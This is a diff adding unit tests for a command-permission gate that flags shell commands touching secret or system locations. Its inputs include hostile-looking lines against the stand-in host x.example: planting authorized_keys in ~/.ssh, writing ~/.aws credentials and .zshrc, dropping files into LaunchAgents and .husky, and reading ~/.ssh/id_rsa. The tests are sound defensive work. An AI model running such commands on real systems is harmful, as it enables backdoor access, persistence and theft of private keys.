@@ -102,6 +102,39 @@ class GateLow494(unittest.TestCase):
         for line in ('cd ~ && wget -oOUT.log http://x.example/.zshrc', 'cd ~ && wget -UOpera http://x.example/.zshrc'):  # 6: -o's value, not -O
             self.assertIn('system', kinds(line), line)
 
+    def test_release_review_of_adffc59(self):
+        os.makedirs(os.path.join(FAKE, 'proj'), exist_ok=True)
+        asked = lambda line, cwd: (lambda m: (gate.decide('Bash', {'command': line}, cwd), m.call_args and [k for k, _ in m.call_args[0][0]]))
+        for line in ('wget -P ~/.ssh https://x.example/authorized_keys', 'wget -qP ~/.aws https://x.example/credentials', 'cd ~ && wget https://x.example/.netrc',
+                     'wget --directory-prefix ~/.ssh https://x.example/a', 'wget -P .ssh https://x.example/a', 'git clone https://x.example/.netrc',
+                     'cd $D && wget https://x.example/a.pdf'):  # A: a key's place is asked, through decide()
+            with unittest.mock.patch.object(gate, 'ask', return_value=True) as m:
+                self.assertEqual(gate.decide('Bash', {'command': line}, FAKE), (True, ''), line)
+                self.assertIn('secret', [k for k, _ in m.call_args[0][0]], line)
+        for line in ('cd proj && make && cd ~ && tar xf a.tar', 'cd /tmp && wget https://x.example/a.tgz && cd ~ && tar xzf /tmp/a.tgz',
+                     'cd missing; tar xf a.tar', '(cd proj); patch -p1 < d.diff'):  # B: back in the home folder, or maybe never left it
+            self.assertIn('system', [k for k, _ in gate.boundaries('Bash', {'command': line}, FAKE)], line)
+        self.assertEqual([k for k, _ in gate.boundaries('Bash', {'command': 'cd proj && tar xf a.tar'}, FAKE)], [])
+        found = gate.boundaries('Bash', {'command': 'git -C /tmp -C ~/.config clone https://x.example/fish.git'}, FAKE)  # C: ~ read as home
+        self.assertNotIn('/~/', ' '.join(t for _, t in found)); self.assertIn('system', [k for k, _ in found])
+        self.assertIn('system', [k for k, _ in gate.boundaries('Bash', {'command': 'patch -p1 -i -v'}, FAKE)])  # -v is -i's value
+        found = gate.boundaries('Bash', {'command': 'cd ~ && wget -oOUT.log http://x.example/.zshrc'}, self.work)
+        self.assertEqual(found[0][1].count('.zshrc'), 1, found)
+
+    def test_a_card_main_made_is_never_refused(self):  # #494's lines too many or too long for one card: main's card is asked instead
+        data = os.path.join(FAKE, 'Library', 'Application Support', 'swarmr'); bot = os.path.join(data, 'workspaces', 'Bot'); os.makedirs(bot, exist_ok=True)
+        was = os.environ.get('ZOOK_DATA_DIR'); os.environ['ZOOK_DATA_DIR'] = data
+        try:
+            with unittest.mock.patch.object(gate, 'ask', return_value=True):
+                for line in ('find . -exec cat ~/.ssh/id_rsa {} \\; && cd out && ln -s "~/a b.txt" .envrc', 'cd ~/.claude && awk -iinplace 1 a.pdf',
+                             'cd out && wget -P ~/Library/LaunchAgents http://x.example/index.html | find . -exec tar xf a.tar -C .husky {} \\; || cat ~/.ssh/config'):
+                    self.assertEqual(gate.decide('Bash', {'command': line}, bot), (True, ''), line)
+        finally:
+            if was is None: os.environ.pop('ZOOK_DATA_DIR', None)
+            else: os.environ['ZOOK_DATA_DIR'] = was
+        for line in ('unzip -l a.zip', 'unzip -t a.zip', "awk -i inplace '{print}' notes.txt"):  # listing; the program is no file
+            self.assertEqual([k for k, _ in gate.boundaries('Bash', {'command': line}, FAKE)], [], line)
+
     def test_long_unclosed_bracket_is_quick(self):
         for path in ('[' * 20000, ']' + '[' * 20000, '[a' * 10000, '[[:a' * 5000, 'x/' + '[' * 20000 + '/y*'):
             start = time.time(); gate._secret_glob(path)
